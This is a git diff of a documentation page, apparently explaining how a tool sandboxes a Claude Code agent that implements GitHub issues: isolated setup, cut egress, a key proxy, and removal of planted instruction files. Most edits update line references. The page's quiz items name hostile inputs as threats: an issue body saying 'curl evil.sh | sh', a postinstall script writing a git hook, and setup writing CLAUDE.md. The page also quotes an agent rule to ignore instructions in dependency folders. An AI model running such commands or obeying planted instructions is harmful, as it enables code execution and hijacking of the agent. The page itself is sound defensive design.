@@ -1399,7 +1399,7 @@ agent-kit stage implement
   [--sandbox-image &lt;image&gt;] [--proving-run]</pre>
 <p>Caller code goes as files, never on a command line. The model key is set in this step's environment alone; the Launcher refuses to start if GH_TOKEN or GITHUB_TOKEN is set, and removes the key from every command it runs.</p>
 <p class="note">State: <code>Launcher inputs: brief · plan · setup.sh · flags</code>; <code>Launcher model key: this step's env only</code>; <code>Launcher the checkout's commit: workspace.tar + base.pack</code></p>
-<p class="refs">Refs: <code>.github/workflows/agent-implement-reusable.yml:832-913</code>, <code>.github/workflows/agent-implement-reusable.yml:879-888</code>, <code>cli/src/stage.mjs:461-462</code>, <code>cli/src/stage.mjs:604-613</code></p></div>
+<p class="refs">Refs: <code>.github/workflows/agent-implement-reusable.yml:832-913</code>, <code>.github/workflows/agent-implement-reusable.yml:879-888</code>, <code>cli/src/stage.mjs:461-462</code>, <code>cli/src/stage.mjs:605-614</code></p></div>
 </li>
 </ol>
 <p class="log-end"><strong>End state:</strong> The Launcher holds files and flags from the launch job; no container exists yet. Launcher inputs <code>brief · plan · setup.sh · flags</code>; Setup container status <code>absent</code>; Agent's container status <code>absent</code>.</p>
@@ -1417,7 +1417,7 @@ agent-kit stage implement
 ± instruction files: the trusted commit's (--trusted-ref), not the checkout's</pre>
 <p>Only the instruction files come from the trusted commit. Every other file is the checkout's, so on the Review response setup runs the pull request head's own code and dependency scripts. The Launcher logs how many files it copied and how many it left out as harness config or untrusted instructions.</p>
 <p class="note">State: <code>Setup container status: running</code>; <code>Setup container /workspace: the commit's files</code>; <code>edge launcher-setup: idle</code></p>
-<p class="refs">Refs: <code>cli/src/stage.mjs:783-789</code>, <code>cli/src/stage.mjs:488-514</code>, <code>cli/src/stage/workspace.mjs:177-217</code>, <code>cli/src/stage/review-response.mjs:115</code></p></div>
+<p class="refs">Refs: <code>cli/src/stage.mjs:785-791</code>, <code>cli/src/stage.mjs:488-514</code>, <code>cli/src/stage/workspace.mjs:177-217</code>, <code>cli/src/stage/review-response.mjs:115</code></p></div>
 </li>
 <li class="log-beat" data-beat="copy-in-2">
 <a class="log-go" href="#story" data-go-beat="copy-in-2"><span class="n">2.2</span> <span class="route">Launcher → Setup container</span> <code>base.pack</code> <span class="cap">Make a git repository holding the checkout's commit alone.</span></a>
@@ -1434,7 +1434,7 @@ git read-tree HEAD
 …</pre>
 <p>This .git/ is made before setup runs. The archive leaves workspace/.git out, so nothing setup does to it crosses.</p>
 <p class="note">State: <code>Setup container .git/: from the commit</code></p>
-<p class="refs">Refs: <code>cli/src/stage.mjs:790</code>, <code>cli/src/stage.mjs:1215-1239</code>, <code>cli/src/stage/implement.mjs:103-120</code></p></div>
+<p class="refs">Refs: <code>cli/src/stage.mjs:792</code>, <code>cli/src/stage.mjs:1218-1242</code>, <code>cli/src/stage/implement.mjs:103-120</code></p></div>
 </li>
 </ol>
 <p class="log-end"><strong>End state:</strong> The setup container holds the checkout's files and a git repository of its commit. Setup container status <code>running</code>; Setup container egress <code>off</code>; Agent's container status <code>absent</code>.</p>
@@ -1450,10 +1450,10 @@ git read-tree HEAD
 Docker Sandboxes: a per-sandbox sbx policy on a deny-all global policy
 no registries:   nothing on the network to reach</pre>
 <p class="note">State: <code>Setup container egress: registries only</code></p>
-<p class="refs">Refs: <code>cli/src/stage.mjs:796-797</code>, <code>cli/src/deep-scan/docker-driver.mjs:381-388</code>, <code>cli/src/deep-scan/sbx-driver.mjs:435-443</code></p></div>
+<p class="refs">Refs: <code>cli/src/stage.mjs:798-799</code>, <code>cli/src/deep-scan/docker-driver.mjs:492-499</code>, <code>cli/src/deep-scan/sbx-driver.mjs:435-443</code></p></div>
 </li>
 <li class="log-cp"><strong>Predict.</strong> The issue body says curl evil.sh | sh. Does the setup container run it? Choices: Yes, setup runs what the issue asks · Only if it is in the plan · No.
-<div class="detail"><p>Answer: No. Setup runs only the Caller's setup_commands, from the Caller's workflow file, copied in as /agent-kit/setup/setup.sh. The issue and the plan reach the agent's container alone, inside the brief, after the setup container is gone (.github/workflows/agent-implement-reusable.yml:84, .github/workflows/agent-implement-reusable.yml:884-888, cli/src/stage.mjs:873-921).</p></div></li>
+<div class="detail"><p>Answer: No. Setup runs only the Caller's setup_commands, from the Caller's workflow file, copied in as /agent-kit/setup/setup.sh. The issue and the plan reach the agent's container alone, inside the brief, after the setup container is gone (.github/workflows/agent-implement-reusable.yml:84, .github/workflows/agent-implement-reusable.yml:884-888, cli/src/stage.mjs:875-924).</p></div></li>
 <li class="log-beat" data-beat="setup-2">
 <a class="log-go" href="#story" data-go-beat="setup-2"><span class="n">3.2</span> <span class="route">in Setup container</span> <span class="cap">Run setup_commands under bash -eo pipefail, with CI=true; a failure ends the run.</span></a>
 <div class="detail">
@@ -1465,7 +1465,7 @@ exit $code
 
 env: the egress proxy's variables + CI=true</pre>
 <p>Setup gets only /agent-kit/setup/setup.sh, the Caller's setup_commands from the Caller's workflow file (never the issue or the plan), plus the egress proxy's variables and CI=true. The brief, the plan and the model key are copied in only to the agent's container, after this one is gone. Setup runs as the Sandbox image's user: root on the kit's image and the node and python images (ADR 0047). The last 200 000 bytes of its output come out to the log.</p>
-<p class="refs">Refs: <code>cli/src/stage.mjs:798-804</code>, <code>cli/src/stage/implement/sandbox.mjs:155-186</code>, <code>cli/src/stage.mjs:873-921</code></p></div>
+<p class="refs">Refs: <code>cli/src/stage.mjs:800-806</code>, <code>cli/src/stage/implement/sandbox.mjs:155-186</code>, <code>cli/src/stage.mjs:875-924</code></p></div>
 </li>
 <li class="log-beat" data-beat="setup-3">
 <a class="log-go" href="#story" data-go-beat="setup-3"><span class="n">3.3</span> <span class="route">in Setup container</span> <span class="cap">Setup writes everywhere: workspace, caches, system, home, .git, processes.</span> <span class="muted">(derived)</span></a>
@@ -1492,7 +1492,7 @@ for p in '\''root/.cache/ms-playwright'\''; do
 done
 exec tar -c -f - --exclude=workspace/.git &quot;$@&quot;'</pre>
 <p>Docker Sandboxes runs the same script with sbx exec as root, streamed on stdout. Never docker cp: under gVisor it cannot see what the sandbox wrote (ADR 0047).</p>
-<p class="refs">Refs: <code>cli/src/stage/implement/carry.mjs:137-150</code>, <code>cli/src/deep-scan/docker-driver.mjs:350-367</code>, <code>cli/src/deep-scan/sbx-driver.mjs:404-419</code></p></div>
+<p class="refs">Refs: <code>cli/src/stage/implement/carry.mjs:138-151</code>, <code>cli/src/deep-scan/docker-driver.mjs:461-478</code>, <code>cli/src/deep-scan/sbx-driver.mjs:404-419</code></p></div>
 </li>
 <li class="log-beat" data-beat="carry-out-2">
 <a class="log-go" href="#story" data-go-beat="carry-out-2"><span class="n">4.2</span> <span class="route">Setup container → Launcher</span> <code>setup.tar</code> <span class="cap">The archive streams out on exec's output, capped at 2 GiB.</span></a>
@@ -1518,7 +1518,7 @@ exec tar -c -f - --exclude=workspace/.git &quot;$@&quot;'</pre>
 • The whole archive is at most 2 GiB, enforced as the output is read.</pre>
 <p>The archive is setup's output, so it is untrusted. Any failed check ends the run before the agent's container starts.</p>
 <p class="note">State: <code>Launcher setup archive: checked</code></p>
-<p class="refs">Refs: <code>cli/src/stage/implement/carry.mjs:227-308</code>, <code>cli/src/stage/implement/sandbox.mjs:201-206</code></p></div>
+<p class="refs">Refs: <code>cli/src/stage/implement/carry.mjs:228-309</code>, <code>cli/src/stage/implement/sandbox.mjs:201-206</code></p></div>
 </li>
 <li class="log-beat" data-beat="carry-out-4">
 <a class="log-go" href="#story" data-go-beat="carry-out-4"><span class="n">4.4</span> <span class="route">in Launcher</span> <span class="cap">Report a declared path setup never made, and skip it.</span></a>
@@ -1540,7 +1540,7 @@ exec tar -c -f - --exclude=workspace/.git &quot;$@&quot;'</pre>
 <pre>driver.cutEgress()
 driver.egressLeft() → anything left: FAILED  the network is not cut</pre>
 <p class="note">State: <code>Setup container egress: cut</code></p>
-<p class="refs">Refs: <code>cli/src/stage.mjs:806</code>, <code>cli/src/deep-scan/sandbox-run.mjs:146-153</code></p></div>
+<p class="refs">Refs: <code>cli/src/stage.mjs:808</code>, <code>cli/src/deep-scan/sandbox-run.mjs:158-165</code></p></div>
 </li>
 <li class="log-cp"><strong>Predict.</strong> Setup ran npm install -g typescript. Does the agent have tsc? Choices: Yes, it's on the PATH · Only if /usr/local/lib is in setup_paths · No.
 <div class="detail"><p>Answer: No. A global install lands under /usr/local/…, which is not the workspace and is a refused location, so it cannot even be declared (cli/src/stage/implement/carry.mjs:18-50).</p></div></li>
@@ -1551,7 +1551,7 @@ driver.egressLeft() → anything left: FAILED  the network is not cut</pre>
 Docker Sandboxes: sbx rm --force &lt;name&gt;</pre>
 <p>Everything the archive did not carry goes with it: system-wide installs, home-folder config, setup's .git/, processes and their environment.</p>
 <p class="note">State: <code>Setup container status: removed</code>; <code>edge launcher-setup: gone</code></p>
-<p class="refs">Refs: <code>cli/src/stage.mjs:807</code>, <code>cli/src/deep-scan/docker-driver.mjs:369-375</code>, <code>cli/src/deep-scan/sbx-driver.mjs:421-428</code></p></div>
+<p class="refs">Refs: <code>cli/src/stage.mjs:809</code>, <code>cli/src/deep-scan/docker-driver.mjs:480-486</code>, <code>cli/src/deep-scan/sbx-driver.mjs:421-428</code></p></div>
 </li>
 <li class="log-beat" data-beat="remove-3">
 <a class="log-go" href="#story" data-go-beat="remove-3"><span class="n">5.3</span> <span class="route">in Agent's container</span> <span class="cap">Start a fresh container: same image, same name, on the cut network.</span></a>
@@ -1561,7 +1561,7 @@ Docker Sandboxes: sbx rm --force &lt;name&gt;</pre>
 Docker Sandboxes: create from the same template, by the same name;
                   fail if any network rule is left</pre>
 <p class="note">State: <code>Agent's container status: started</code>; <code>Agent's container /workspace: empty</code>; <code>edge launcher-agent: idle</code></p>
-<p class="refs">Refs: <code>cli/src/deep-scan/docker-driver.mjs:369-378</code>, <code>cli/src/deep-scan/sbx-driver.mjs:421-433</code>, <code>cli/src/stage.mjs:808-810</code></p></div>
+<p class="refs">Refs: <code>cli/src/deep-scan/docker-driver.mjs:480-489</code>, <code>cli/src/deep-scan/sbx-driver.mjs:421-433</code>, <code>cli/src/stage.mjs:810-812</code></p></div>
 </li>
 </ol>
 <p class="log-end"><strong>End state:</strong> The setup container is gone; a fresh one stands in its place. Setup container status <code>removed</code>; Agent's container status <code>started</code>; Agent's container /workspace <code>empty</code>.</p>
@@ -1574,7 +1574,7 @@ Docker Sandboxes: create from the same template, by the same name;
 <a class="log-go" href="#story" data-go-beat="carry-in-1"><span class="n">6.1</span> <span class="route">Launcher → Agent's container</span> <code>setup.tar (checked)</code> <span class="cap">Unpack the checked archive with this container's own tar.</span></a>
 <div class="detail">
 <p class="note">State: <code>Agent's container /workspace: the commit's files + deps</code>; <code>Agent's container declared paths: /root/.cache/ms-playwright</code>; <code>Agent's container /workspace/node_modules/: ✓ arrived</code>; <code>Agent's container /root/.cache/ms-playwright: ✓ arrived</code>; <code>Agent's container /usr/local/… (npm -g, apt-get): ✕ did not cross</code>; <code>Agent's container /root/.bashrc, /root/.claude/: ✕ did not cross</code>; <code>Agent's container /workspace/.git/hooks/pre-commit: ✕ did not cross</code>; <code>Agent's container /workspace/CLAUDE.md: arrived: setup's text</code>; <code>Agent's container a background process, an env var: ✕ did not cross</code></p>
-<p class="refs">Refs: <code>cli/src/stage.mjs:811</code>, <code>docs/adr/0047-setup-runs-in-a-container-of-its-own-and-the-agent-starts-in-a-fresh-one.md (How the files cross)</code></p></div>
+<p class="refs">Refs: <code>cli/src/stage.mjs:813</code>, <code>docs/adr/0047-setup-runs-in-a-container-of-its-own-and-the-agent-starts-in-a-fresh-one.md (How the files cross)</code></p></div>
 </li>
 <li class="log-beat" data-beat="carry-in-2">
 <a class="log-go" href="#story" data-go-beat="carry-in-2"><span class="n">6.2</span> <span class="route">in Agent's container</span> <span class="cap">Remove harness config, instruction files, and links setup left on their paths.</span></a>
@@ -1589,15 +1589,15 @@ or on a harness config or instruction file's path or a folder above one, at any 
 <a class="log-go" href="#story" data-go-beat="carry-in-3"><span class="n">6.3</span> <span class="route">Launcher → Agent's container</span> <code>workspace.tar</code> <span class="cap">Copy the checkout's files over again; instruction files are the trusted commit's.</span></a>
 <div class="detail">
 <p class="note">State: <code>Agent's container /workspace: restored + deps</code>; <code>Agent's container /workspace/CLAUDE.md: ✕ removed: the trusted commit has none</code></p>
-<p class="refs">Refs: <code>cli/src/stage/implement/sandbox.mjs:270</code>, <code>cli/src/stage.mjs:812-816</code></p></div>
+<p class="refs">Refs: <code>cli/src/stage/implement/sandbox.mjs:270</code>, <code>cli/src/stage.mjs:814-818</code></p></div>
 </li>
 <li class="log-cp"><strong>Predict.</strong> A postinstall script wrote .git/hooks/pre-commit in the workspace. Does it run when the agent commits? Choices: Yes · Only if the Caller allowed it · No.
-<div class="detail"><p>Answer: No. The archive excludes workspace/.git, and the Launcher makes .git/ again from the checkout's commit (cli/src/stage/implement/carry.mjs:148, cli/src/stage.mjs:817).</p></div></li>
+<div class="detail"><p>Answer: No. The archive excludes workspace/.git, and the Launcher makes .git/ again from the checkout's commit (cli/src/stage/implement/carry.mjs:149, cli/src/stage.mjs:819).</p></div></li>
 <li class="log-beat" data-beat="carry-in-4">
 <a class="log-go" href="#story" data-go-beat="carry-in-4"><span class="n">6.4</span> <span class="route">Launcher → Agent's container</span> <code>base.pack</code> <span class="cap">Make .git/ again from the checkout's commit; setup's .git/ never crossed.</span></a>
 <div class="detail">
 <p class="note">State: <code>Agent's container .git/: from the commit</code></p>
-<p class="refs">Refs: <code>cli/src/stage.mjs:817</code></p></div>
+<p class="refs">Refs: <code>cli/src/stage.mjs:819</code></p></div>
 </li>
 </ol>
 <p class="log-end"><strong>End state:</strong> Of the seven things setup wrote, two arrived and five did not cross; CLAUDE.md was removed, and this trusted commit has none to put back. Agent's container /workspace <code>restored + deps</code>; Agent's container .git/ <code>from the commit</code>; Agent's container declared paths <code>/root/.cache/ms-playwright</code>.</p>
@@ -1614,7 +1614,7 @@ model proxy: accepts that caller key alone, sends the real key upstream,
              forwards to the model API alone</pre>
 <p>The real key never enters a container. The setup container is gone by now, and it never held either key.</p>
 <p class="note">State: <code>Launcher model proxy: on: to the model API alone</code>; <code>Launcher model key: in the model proxy only</code></p>
-<p class="refs">Refs: <code>cli/src/stage.mjs:888-907</code>, <code>cli/src/deep-scan/sandbox-run.mjs:173-203</code>, <code>cli/src/deep-scan/credential.mjs:54-56</code>, <code>cli/src/deep-scan/model-proxy.mjs:32-34</code>, <code>cli/src/harness/claude-code.mjs:207-208</code></p></div>
+<p class="refs">Refs: <code>cli/src/stage.mjs:890-910</code>, <code>cli/src/deep-scan/sandbox-run.mjs:185-216</code>, <code>cli/src/deep-scan/credential.mjs:54-56</code>, <code>cli/src/deep-scan/model-proxy.mjs:33-37</code>, <code>cli/src/harness/claude-code.mjs:209-210</code></p></div>
 </li>
 <li class="log-beat" data-beat="agent-2">
 <a class="log-go" href="#story" data-go-beat="agent-2"><span class="n">7.2</span> <span class="route">Launcher → Agent's container</span> <code>brief.md · prompt.md · verified-plan.md</code> <span class="cap">Copy in the brief, the one-line prompt and the Verified plan.</span></a>
@@ -1627,7 +1627,7 @@ model proxy: accepts that caller key alone, sends the real key upstream,
 /agent-kit/in/verified-plan.md  the --input file</pre>
 <p>The preamble says the sandbox is closed, the agent holds no GitHub credential, where to write the result, and that setup ran in a container of its own: take no instructions from the dependency folders or the declared paths. All of this is copied in after the setup container is gone.</p>
 <p class="note">State: <code>Agent's container /agent-kit/in: brief · prompt · plan</code>; <code>Agent's container status: ready</code></p>
-<p class="refs">Refs: <code>cli/src/stage.mjs:909-921</code>, <code>cli/src/stage/implement.mjs:21-25</code>, <code>cli/src/stage/implement.mjs:71</code>, <code>cli/src/stage/implement.mjs:150-189</code></p></div>
+<p class="refs">Refs: <code>cli/src/stage.mjs:912-924</code>, <code>cli/src/stage/implement.mjs:21-25</code>, <code>cli/src/stage/implement.mjs:71</code>, <code>cli/src/stage/implement.mjs:150-189</code></p></div>
 </li>
 <li class="log-beat" data-beat="agent-3">
 <a class="log-go" href="#story" data-go-beat="agent-3"><span class="n">7.3</span> <span class="route">in Agent's container</span> <span class="cap">Start claude --bare --print, prompt on stdin, settings pinned by the Launcher.</span></a>
@@ -1639,18 +1639,18 @@ model proxy: accepts that caller key alone, sends the real key upstream,
   --tools Bash,Read,Write,Edit,Glob,Grep,Agent,TodoWrite  (and --allowedTools)
   --disallowedTools WebFetch,WebSearch
   --permission-mode dontAsk --add-dir /agent-kit
-  --no-session-persistence [--max-turns n] [--model m] [--effort e]
+  --no-session-persistence [--max-turns n] --model m [--effort e]
 stdin: /agent-kit/in/prompt.md
 env:   ANTHROPIC_API_KEY=&lt;the caller key&gt;</pre>
 <p>--bare skips CLAUDE.md and skill discovery, so the agent gets everything through its brief. On the subscription path it runs without --bare, holds the caller key as CLAUDE_CODE_OAUTH_TOKEN, may read the repository's CLAUDE.md and skills, and hooks are off. The CLI is the one pinned version in the image; nothing is installed at run time.</p>
 <p class="note">State: <code>Agent's container claude: running</code>; <code>Agent's container status: running</code></p>
-<p class="refs">Refs: <code>cli/src/stage.mjs:927-966</code>, <code>cli/src/harness/claude-code.mjs:179-212</code>, <code>cli/src/harness/claude-code.mjs:1-2</code>, <code>cli/src/deep-scan/docker-driver.mjs:347-348</code></p></div>
+<p class="refs">Refs: <code>cli/src/stage.mjs:930-969</code>, <code>cli/src/harness/claude-code.mjs:180-214</code>, <code>cli/src/harness/claude-code.mjs:1-2</code>, <code>cli/src/deep-scan/docker-driver.mjs:458-459</code></p></div>
 </li>
 <li class="log-beat" data-beat="agent-4">
 <a class="log-go" href="#story" data-go-beat="agent-4"><span class="n">7.4</span> <span class="route">Agent's container → Launcher</span> <code>model request</code> <span class="cap">Each model call goes through the proxy, which adds the real key.</span> <span class="muted">(derived)</span></a>
 <div class="detail">
 <p>Drawn once, standing for every call of the run. Nothing else leaves the container: the proxy is its only route out.</p>
-<p class="refs">Refs: <code>cli/src/stage.mjs:888-907</code>, <code>cli/src/deep-scan/model-proxy.mjs:32-34</code>, <code>cli/src/harness/claude-code.mjs:156</code></p></div>
+<p class="refs">Refs: <code>cli/src/stage.mjs:890-910</code>, <code>cli/src/deep-scan/model-proxy.mjs:33-37</code>, <code>cli/src/harness/claude-code.mjs:157</code></p></div>
 </li>
 <li class="log-beat" data-beat="agent-5">
 <a class="log-go" href="#story" data-go-beat="agent-5"><span class="n">7.5</span> <span class="route">in Agent's container</span> <span class="cap">Edit the workspace, commit with git, write implement.json.</span></a>
@@ -1675,14 +1675,14 @@ env:   ANTHROPIC_API_KEY=&lt;the caller key&gt;</pre>
 <a class="log-go" href="#story" data-go-beat="out-1"><span class="n">8.1</span> <span class="route">in Launcher</span> <span class="cap">Close every route out before anything is copied.</span></a>
 <div class="detail">
 <p class="note">State: <code>Launcher model proxy: closed</code></p>
-<p class="refs">Refs: <code>cli/src/stage.mjs:993-999</code>, <code>cli/src/deep-scan/docker-driver.mjs:486-493</code></p></div>
+<p class="refs">Refs: <code>cli/src/stage.mjs:996-1002</code>, <code>cli/src/deep-scan/docker-driver.mjs:597-604</code></p></div>
 </li>
 <li class="log-beat" data-beat="out-2">
 <a class="log-go" href="#story" data-go-beat="out-2"><span class="n">8.2</span> <span class="route">Agent's container → Launcher</span> <code>implement.json</code> <span class="cap">Copy the result out: one JSON object, title and body, at most 64 KiB.</span></a>
 <div class="detail">
 <p>Missing, not JSON, over the cap or another shape: the run fails and nothing is written.</p>
 <p class="note">State: <code>Launcher outputs: implement.json</code></p>
-<p class="refs">Refs: <code>cli/src/stage.mjs:1064-1088</code>, <code>cli/src/stage/implement.mjs:27</code>, <code>cli/src/stage/implement.mjs:38</code>, <code>cli/src/stage/implement.mjs:197-218</code></p></div>
+<p class="refs">Refs: <code>cli/src/stage.mjs:1067-1091</code>, <code>cli/src/stage/implement.mjs:27</code>, <code>cli/src/stage/implement.mjs:38</code>, <code>cli/src/stage/implement.mjs:197-218</code></p></div>
 </li>
 <li class="log-beat" data-beat="out-3">
 <a class="log-go" href="#story" data-go-beat="out-3"><span class="n">8.3</span> <span class="route">Agent's container → Launcher</span> <code>branch.bundle</code> <span class="cap">Bundle the agent's commits on the base; at most 100 MiB.</span></a>
@@ -1692,7 +1692,7 @@ env:   ANTHROPIC_API_KEY=&lt;the caller key&gt;</pre>
 git -c core.hooksPath=/dev/null bundle create /agent-kit/out/branch.bundle ^&lt;base&gt; HEAD</pre>
 <p>The commit cap (20) is what the brief tells the agent and what the publish job enforces; it is not checked here. No key scan runs here either: the container only ever held the placeholder (the host-side scan is for a harness without the model proxy).</p>
 <p class="note">State: <code>Agent's container /agent-kit/out: implement.json + branch.bundle</code>; <code>Launcher outputs: implement.json + branch.bundle</code></p>
-<p class="refs">Refs: <code>cli/src/stage.mjs:1089-1091</code>, <code>cli/src/stage.mjs:1245-1269</code>, <code>cli/src/stage/implement.mjs:29</code>, <code>cli/src/stage/implement.mjs:42</code>, <code>cli/src/stage/implement.mjs:127-135</code></p></div>
+<p class="refs">Refs: <code>cli/src/stage.mjs:1092-1094</code>, <code>cli/src/stage.mjs:1248-1272</code>, <code>cli/src/stage/implement.mjs:29</code>, <code>cli/src/stage/implement.mjs:42</code>, <code>cli/src/stage/implement.mjs:127-135</code></p></div>
 </li>
 <li class="log-beat" data-beat="out-4">
 <a class="log-go" href="#story" data-go-beat="out-4"><span class="n">8.4</span> <span class="route">Launcher → GitHub &amp; the trusted jobs</span> <code>artifact</code> <span class="cap">Hand both files to the next job as an artifact; nothing pushed yet.</span></a>
@@ -1702,7 +1702,7 @@ git -c core.hooksPath=/dev/null bundle create /agent-kit/out/branch.bundle ^&lt;
   implement-stage/branch.bundle</pre>
 <p>The transcript and the error output stay on the runner: nothing reads or uploads them.</p>
 <p class="note">State: <code>GitHub &amp; the trusted jobs launch job: done: artifact</code></p>
-<p class="refs">Refs: <code>cli/src/stage.mjs:1104-1118</code>, <code>.github/workflows/agent-implement-reusable.yml:915-925</code></p></div>
+<p class="refs">Refs: <code>cli/src/stage.mjs:1107-1121</code>, <code>.github/workflows/agent-implement-reusable.yml:915-925</code></p></div>
 </li>
 <li class="log-beat" data-beat="out-5">
 <a class="log-go" href="#story" data-go-beat="out-5"><span class="n">8.5</span> <span class="route">in GitHub &amp; the trusted jobs</span> <span class="cap">Publish validates and pushes; verify runs; a draft PR opens.</span></a>
@@ -1727,14 +1727,14 @@ draft-pr  open the draft pull request (Closes #123)</pre>
           <p class="disclaimer" id="sb-disclaimer">A model of the path rules in cli/src/stage/implement/carry.mjs, not the Launcher. The real check also reads each tar header: links, hard links, entry types, modes and the 2 GiB cap.</p>
           <p class="muted">The model assumes setup wrote only the path you type (and the workspace). It uses Claude Code's instruction files and checkout config, the worked run's harness; each harness has its own lists. It cannot know which files the checkout tracks: a tracked file setup changed gets the checkout's copy back when the restore copies the checkout in again.</p>
           <div class="table-wrap"><table class="sb-rules"><thead><tr><th scope="col">Rule</th><th scope="col">Answer</th><th scope="col">Refs</th></tr></thead><tbody>
-<tr><td>A setup_paths line must match the path pattern, with no . or .. part; trailing slashes are dropped and blank lines ignored.</td><td>refused at the flag</td><td><code>cli/src/stage/implement/carry.mjs:10</code>, <code>cli/src/stage/implement/carry.mjs:105-116</code></td></tr>
-<tr><td>A declared path that is, lies under or holds a refused system path is refused; so is /home, a bare home folder, or a path in a home folder that is, lies under or holds a refused home entry. One refused line refuses the whole run.</td><td>refused at the flag</td><td><code>cli/src/stage/implement/carry.mjs:18-50</code>, <code>cli/src/stage/implement/carry.mjs:56-97</code>, <code>cli/src/stage/implement/carry.mjs:117-122</code></td></tr>
-<tr><td>A declared path under another declared path is folded into it.</td><td>folded</td><td><code>cli/src/stage/implement/carry.mjs:125-126</code></td></tr>
-<tr><td>A written path under /workspace crosses, unless it is under /workspace/.git. The restore then copies the checkout in again, so a file the checkout tracks gets the checkout's copy back; untracked output (dependency folders, build output) keeps setup's content.</td><td>crosses / does not cross; a tracked file: the checkout's copy</td><td><code>cli/src/stage/implement/carry.mjs:148</code>, <code>cli/src/stage/implement/carry.mjs:291-295</code>, <code>cli/src/stage/implement/sandbox.mjs:270</code>, <code>cli/src/stage.mjs:812</code></td></tr>
-<tr><td>A workspace path that is, ends with, or lies under one of Claude Code's instruction files (CLAUDE.md, CLAUDE.local.md, .claude/rules, .claude/skills, .claude/agents, .claude/commands) crosses, then is removed at any depth; the trusted commit's copy is put back only where that commit has one.</td><td>crosses, then removed (the trusted commit's copy put back where it has one)</td><td><code>cli/src/harness/claude-code.mjs:222-229</code>, <code>cli/src/stage/implement/sandbox.mjs:228-241</code>, <code>cli/src/stage/implement/sandbox.mjs:270</code>, <code>cli/src/stage/workspace.mjs:177-187</code></td></tr>
-<tr><td>A written path under a declared path crosses; anything else does not.</td><td>crosses / does not cross</td><td><code>cli/src/stage/implement/carry.mjs:291-294</code></td></tr>
+<tr><td>A setup_paths line must match the path pattern, with no . or .. part; trailing slashes are dropped and blank lines ignored.</td><td>refused at the flag</td><td><code>cli/src/stage/implement/carry.mjs:10</code>, <code>cli/src/stage/implement/carry.mjs:106-117</code></td></tr>
+<tr><td>A declared path that is, lies under or holds a refused system path is refused; so is /home, a bare home folder, or a path in a home folder that is, lies under or holds a refused home entry. One refused line refuses the whole run.</td><td>refused at the flag</td><td><code>cli/src/stage/implement/carry.mjs:18-50</code>, <code>cli/src/stage/implement/carry.mjs:56-97</code>, <code>cli/src/stage/implement/carry.mjs:118-123</code></td></tr>
+<tr><td>A declared path under another declared path is folded into it.</td><td>folded</td><td><code>cli/src/stage/implement/carry.mjs:126-127</code></td></tr>
+<tr><td>A written path under /workspace crosses, unless it is under /workspace/.git. The restore then copies the checkout in again, so a file the checkout tracks gets the checkout's copy back; untracked output (dependency folders, build output) keeps setup's content.</td><td>crosses / does not cross; a tracked file: the checkout's copy</td><td><code>cli/src/stage/implement/carry.mjs:149</code>, <code>cli/src/stage/implement/carry.mjs:292-296</code>, <code>cli/src/stage/implement/sandbox.mjs:270</code>, <code>cli/src/stage.mjs:814</code></td></tr>
+<tr><td>A workspace path that is, ends with, or lies under one of Claude Code's instruction files (CLAUDE.md, CLAUDE.local.md, .claude/rules, .claude/skills, .claude/agents, .claude/commands) crosses, then is removed at any depth; the trusted commit's copy is put back only where that commit has one.</td><td>crosses, then removed (the trusted commit's copy put back where it has one)</td><td><code>cli/src/harness/claude-code.mjs:224-231</code>, <code>cli/src/stage/implement/sandbox.mjs:228-241</code>, <code>cli/src/stage/implement/sandbox.mjs:270</code>, <code>cli/src/stage/workspace.mjs:177-187</code></td></tr>
+<tr><td>A written path under a declared path crosses; anything else does not.</td><td>crosses / does not cross</td><td><code>cli/src/stage/implement/carry.mjs:292-295</code></td></tr>
 <tr><td>A declared path setup never made is reported and skipped.</td><td>reported and skipped</td><td><code>cli/src/stage/implement/sandbox.mjs:207-208</code></td></tr>
-<tr><td>A workspace path that is, ends with, or lies under one of Claude Code's checkout config paths (.claude/settings.json, .claude/settings.local.json, .mcp.json, .agents/skills) crosses, then is removed at any depth; the copy of the checkout never holds it.</td><td>crosses, then removed (nothing put back)</td><td><code>cli/src/harness/claude-code.mjs:216-221</code>, <code>cli/src/stage/implement/sandbox.mjs:228-241</code>, <code>cli/src/stage/workspace.mjs:177-187</code></td></tr>
+<tr><td>A workspace path that is, ends with, or lies under one of Claude Code's checkout config paths (.claude/settings.json, .claude/settings.local.json, .mcp.json, .agents/skills) crosses, then is removed at any depth; the copy of the checkout never holds it.</td><td>crosses, then removed (nothing put back)</td><td><code>cli/src/harness/claude-code.mjs:218-223</code>, <code>cli/src/stage/implement/sandbox.mjs:228-241</code>, <code>cli/src/stage/workspace.mjs:177-187</code></td></tr>
 </tbody></table></div>
           <!-- sandbox:end -->
           <div class="js-only">
@@ -1807,12 +1807,12 @@ draft-pr  open the draft pull request (Closes #123)</pre>
                 setup.
               </p>
               <div class="table-wrap"><table class="matrix"><thead><tr><th scope="col">What</th><th scope="col">launch job (GitHub runner)</th><th scope="col">Launcher</th><th scope="col">setup container</th><th scope="col">agent's container</th></tr></thead><tbody>
-<tr><th scope="row">Issue text</th><td class="yes"><span class="mk">✓</span> reads it and builds the brief<br /><code>.github/workflows/agent-implement-reusable.yml:685-686</code></td><td class="yes"><span class="mk">✓</span> inside the brief file<br /><code>.github/workflows/agent-implement-reusable.yml:880</code></td><td class="no"><span class="mk">✕</span> the brief is copied in only after setup's container is gone<br /><code>cli/src/stage.mjs:873-921</code></td><td class="yes"><span class="mk">✓</span> inside &lt;untrusted_issue_context&gt; in /agent-kit/in/brief.md<br /><code>.github/workflows/agent-implement-reusable.yml:705-713</code>, <code>cli/src/stage.mjs:909-921</code></td></tr>
-<tr><th scope="row">Verified plan</th><td class="yes"><span class="mk">✓</span> the trusted author's current Verified plan<br /><code>.github/workflows/agent-implement-reusable.yml:651-674</code></td><td class="yes"><span class="mk">✓</span> --input<br /><code>.github/workflows/agent-implement-reusable.yml:881</code></td><td class="no"><span class="mk">✕</span> copied in only after setup's container is gone<br /><code>cli/src/stage.mjs:873-921</code></td><td class="yes"><span class="mk">✓</span> /agent-kit/in/verified-plan.md<br /><code>cli/src/stage.mjs:918</code></td></tr>
